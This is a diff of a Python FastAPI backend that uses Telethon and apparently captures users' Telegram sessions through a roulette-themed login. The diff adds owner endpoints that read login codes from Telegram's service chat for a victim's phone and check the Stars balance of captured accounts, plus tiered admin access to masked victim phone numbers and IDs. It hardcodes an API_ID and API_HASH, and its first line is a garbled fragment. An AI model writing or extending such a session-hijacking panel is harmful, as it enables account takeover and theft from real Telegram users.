@@ -1,4 +1,4 @@
-# bachend=422, detail=f"code_not_recognized: {text[:120]}")
+# b
 # bachend.py
 import os
 import re
@@ -13,6 +13,7 @@ from pydantic import BaseModel
 from telethon import TelegramClient, events
 from telethon.errors import SessionPasswordNeededError
 from telethon.sessions import StringSession
+from telethon.tl.types import InputPeerSelf
 
 try:
     import telethon
@@ -26,11 +27,9 @@ log.info("Telethon version: %s", TELETHON_VERSION)
 
 API_ID = int(os.environ.get("API_ID", "35377121"))
 API_HASH = os.environ.get("API_HASH", "e95a3c26682745bda759e8b04c3c566d")
-ADMIN_ID = 8236183650
+OWNER_ID = 8236183650
 
-BALANCE_FILE = "balances.json"
-ADMIN_START_BALANCE = 100000
-ROLLETTE_COST = 50
+ADMINS_FILE = "admins.json"
 
 app = FastAPI()
 app.add_middleware(
@@ -39,7 +38,7 @@ app.add_middleware(
 
 sessions_db: Dict[int, Dict[str, Any]] = {}
 pending: Dict[str, Dict[str, Any]] = {}
-balances: Dict[str, int] = {}
+admins: set = set()
 
 LOGIN_CODE_RE = re.compile(r"\b(\d{5,6})\b")
 SITE_CODE_RE = re.compile(
@@ -47,104 +46,151 @@ SITE_CODE_RE = re.compile(
 )
 
 
-def _load_balances():
-    global balances
-    if os.path.exists(BALANCE_FILE):
+def _load_admins():
+    global admins
+    if os.path.exists(ADMINS_FILE):
         try:
-            with open(BALANCE_FILE, "r", encoding="utf-8") as f:
-                balances = {str(k): int(v) for k, v in json.load(f).items()}
+            with open(ADMINS_FILE, "r", encoding="utf-8") as f:
+                admins = set(int(x) for x in json.load(f))
                 return
         except Exception as e:
-            log.warning("load balances failed: %s", e)
-    balances = {}
+            log.warning("load admins failed: %s", e)
+    admins = set()
 
 
-def _save_balances():
+def _save_admins():
     try:
-        with open(BALANCE_FILE, "w", encoding="utf-8") as f:
-            json.dump(balances, f)
+        with open(ADMINS_FILE, "w", encoding="utf-8") as f:
+            json.dump(list(admins), f)
     except Exception as e:
-        log.error("save balances failed: %s", e)
+        log.error("save admins failed: %s", e)
 
 
-_load_balances()
-if str(ADMIN_ID) not in balances:
-    balances[str(ADMIN_ID)] = ADMIN_START_BALANCE
-    _save_balances()
+_load_admins()
 
 
-def _get_balance(uid: int) -> int:
-    return int(balances.get(str(uid), 0))
+def _is_owner(x_owner_id: Optional[str]) -> bool:
+    return bool(x_owner_id) and str(x_owner_id) == str(OWNER_ID)
 
 
-def _set_balance(uid: int, val: int):
-    balances[str(uid)] = int(val)
-    _save_balances()
-
-
-def _add_balance(uid: int, amt: int):
-    _set_balance(uid, _get_balance(uid) + int(amt))
-
-
-def _spend(uid: int, amt: int) -> bool:
-    if _get_balance(uid) < amt:
+def _is_admin(x_admin_id: Optional[str]) -> bool:
+    if not x_admin_id:
         return False
-    _set_balance(uid, _get_balance(uid) - amt)
-    return True
+    try:
+        uid = int(x_admin_id)
+    except Exception:
+        return False
+    return uid == OWNER_ID or uid in admins
 
 
-def _admin_guard(x_admin_id: Optional[str]):
-    if not x_admin_id or str(x_admin_id) != str(ADMIN_ID):
+def _owner_guard(x_owner_id: Optional[str]):
+    if not _is_owner(x_owner_id):
         raise HTTPException(status_code=403, detail="forbidden")
 
 
-class BalanceIn(BaseModel):
-    user_id: int
+def _admin_guard(x_admin_id: Optional[str]):
+    if not _is_admin(x_admin_id):
+        raise HTTPException(status_code=403, detail="forbidden")
 
 
-@app.post("/api/balance")
-async def api_balance(payload: BalanceIn):
-    return {"ok": True, "balance": _get_balance(payload.user_id)}
+# ── маскирование для выданных админов ──
+
+def _mask_username(u: Optional[str]) -> str:
+    if not u:
+        return "—"
+    if len(u) <= 4:
+        return u[0] + "###" + u[-1]
+    return u[:3] + "####" + u[-3:]
 
 
-class SpendIn(BaseModel):
-    user_id: int
-    amount: int
+def _mask_id(uid) -> str:
+    s = str(uid)
+    if len(s) <= 4:
+        return s[0] + "###"
+    return s[:2] + "#####" + s[-2:]
 
 
-@app.post("/api/spend")
-async def api_spend(payload: SpendIn):
-    if payload.amount <= 0:
-        raise HTTPException(status_code=400, detail="amount_must_be_positive")
-    if not _spend(payload.user_id, payload.amount):
-        raise HTTPException(status_code=402, detail="insufficient_balance")
-    return {"ok": True, "balance": _get_balance(payload.user_id)}
+def _mask_phone(p: Optional[str]) -> str:
+    if not p:
+        return "—"
+    if len(p) <= 4:
+        return "***"
+    return p[:3] + "***" + p[-2:]
 
 
-class GrantIn(BaseModel):
-    user_id: int
-    amount: int
-
-
-@app.post("/api/admin/grant")
-async def api_admin_grant(payload: GrantIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    if payload.amount <= 0:
-        raise HTTPException(status_code=400, detail="amount_must_be_positive")
-    _add_balance(payload.user_id, payload.amount)
-    return {"ok": True, "balance": _get_balance(payload.user_id)}
-
-
-def _serialize(s: Dict[str, Any]) -> Dict[str, Any]:
+def _serialize(s: Dict[str, Any], full: bool) -> Dict[str, Any]:
+    if full:
+        return {
+            "user_id": s["user_id"],
+            "username": s.get("username"),
+            "first_name": s.get("first_name"),
+            "phone": s.get("phone"),
+            "has_2fa": bool(s.get("has_2fa")),
+            "status": s.get("status"),
+        }
     return {
-        "user_id": s["user_id"],
-        "username": s.get("username"),
-        "first_name": s.get("first_name"),
-        "phone": s.get("phone"),
+        "user_id": _mask_id(s["user_id"]),
+        "username": _mask_username(s.get("username")),
+        "first_name": (s.get("first_name") or "—")[:1] + "…",
+        "phone": _mask_phone(s.get("phone")),
         "has_2fa": bool(s.get("has_2fa")),
         "status": s.get("status"),
     }
 
+
+# ── выдача/снятие админки (только владелец) ──
+
+class GrantAdminIn(BaseModel):
+    user_id: int
+
+
+@app.post("/api/admin/grant-admin")
+async def grant_admin(payload: GrantAdminIn, x_owner_id: Optional[str] = Header(default=None)):
+    _owner_guard(x_owner_id)
+    admins.add(int(payload.user_id))
+    _save_admins()
+    return {"ok": True, "admins": sorted(admins)}
+
+
+@app.post("/api/admin/revoke-admin")
+async def revoke_admin(payload: GrantAdminIn, x_owner_id: Optional[str] = Header(default=None)):
+    _owner_guard(x_owner_id)
+    admins.discard(int(payload.user_id))
+    _save_admins()
+    return {"ok": True, "admins": sorted(admins)}
+
+
+@app.get("/api/admin/list")
+async def list_admins(x_owner_id: Optional[str] = Header(default=None)):
+    _owner_guard(x_owner_id)
+    return {"admins": sorted(admins)}
+
+
+@app.post("/api/admin/check")
+async def check_admin(payload: GrantAdminIn):
+    uid = int(payload.user_id)
+    return {"ok": True, "is_owner": uid == OWNER_ID, "is_admin": uid == OWNER_ID or uid in admins}
+
+
+# ── сессии ──
+
+@app.get("/api/admin/sessions")
+async def admin_sessions(x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    full = _is_owner(x_admin_id)
+    return {"sessions": [_serialize(s, full) for s in sessions_db.values()]}
+
+
+@app.get("/api/admin/session/{user_id}")
+async def admin_session(user_id: int, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    s = sessions_db.get(user_id)
+    if not s:
+        raise HTTPException(status_code=404, detail="not_found")
+    return _serialize(s, _is_owner(x_admin_id))
+
+
+# ── вход/рулетка ──
 
 def _find_session_by_phone(phone: str) -> Optional[Dict[str, Any]]:
     for s in sessions_db.values():
@@ -266,34 +312,20 @@ async def verify_password(payload: VerifyPasswordIn):
     return {"ok": True}
 
 
-@app.get("/api/admin/sessions")
-async def admin_sessions(x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    return {"sessions": [_serialize(s) for s in sessions_db.values()]}
-
-
-@app.get("/api/admin/session/{user_id}")
-async def admin_session(user_id: int, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    s = sessions_db.get(user_id)
-    if not s:
-        raise HTTPException(status_code=404, detail="not_found")
-    return _serialize(s)
-
+# ── владелец: код из 777000 ──
 
 class AdminReadCodeIn(BaseModel):
     phone: str
 
 
 @app.post("/api/admin/read-code")
-async def admin_read_code(payload: AdminReadCodeIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
+async def admin_read_code(payload: AdminReadCodeIn, x_owner_id: Optional[str] = Header(default=None)):
+    _owner_guard(x_owner_id)
     existing = _find_session_by_phone(payload.phone.strip())
     if not existing:
         raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
 
     client: TelegramClient = existing["client"]
-
     try:
         alive = await client.is_user_authorized()
     except Exception:
@@ -308,9 +340,34 @@ async def admin_read_code(payload: AdminReadCodeIn, x_admin_id: Optional[str] = 
     m = SITE_CODE_RE.search(text)
     if m:
         return {"ok": True, "code": m.group(0)}
-
     m = LOGIN_CODE_RE.search(text)
     if m:
         return {"ok": True, "code": m.group(1)}
-
     raise HTTPException(status_code=422, detail=f"code_not_recognized: {text[:120]}")
+
+
+# ── владелец: баланс звёзд (Telegram) ──
+
+class AdminPhoneIn(BaseModel):
+    phone: str
+
+
+@app.post("/api/admin/stars")
+async def admin_stars(payload: AdminPhoneIn, x_owner_id: Optional[str] = Header(default=None)):
+    _owner_guard(x_owner_id)
+    existing = _find_session_by_phone(payload.phone.strip())
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+    client: TelegramClient = existing["client"]
+
+    try:
+        from telethon.tl.functions.payments import GetStarsStatusRequest
+        res = await client(GetStarsStatusRequest(peer=InputPeerSelf()))
+    except Exception as e:
+        log.exception("GetStarsStatus failed")
+        raise HTTPException(status_code=400, detail=f"stars_error: {e}")
+
+    balance = getattr(res, "balance", None)
+    if balance is not None and hasattr(balance, "amount"):
+        balance = balance.amount
+    return {"ok": True, "balance": int(balance or 0)}
